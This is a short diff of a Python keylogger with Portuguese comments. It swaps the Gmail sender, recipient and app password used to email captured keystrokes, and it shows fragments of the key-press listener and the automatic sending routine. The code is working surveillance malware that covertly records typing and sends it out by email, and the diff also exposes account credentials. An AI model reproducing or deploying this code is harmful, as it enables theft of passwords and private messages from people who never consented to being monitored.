@@ -6,9 +6,9 @@ from threading import Timer
 log = ""
 
 #CONFIGURAÇÕES DE E-MAIL 
-EMAIL_ORIGEM = "demokeylogger0@gmail.com"
-EMAIL_DESTINO= "demokeylogger0@gmail.com"
-SENHA_EMAIL = "wxee vdxg lkws lbyi"
+EMAIL_ORIGEM = "cybertest@gmail.com"
+EMAIL_DESTINO= "cybertest@gmail.com"
+SENHA_EMAIL = "egtx fdwc rqss kcte"
 
 def enviar_email():
     global log 
@@ -44,7 +44,7 @@ def on_press(key):
         elif keyboard.Key.backspace:
             log+="[<]"
         else:
-            pass # Ignorar control, shift, etc...
+            pass 
 
 # Inicia o keylogger e o envio automático
 with keyboard.Listener(on_press=on_press) as listener:
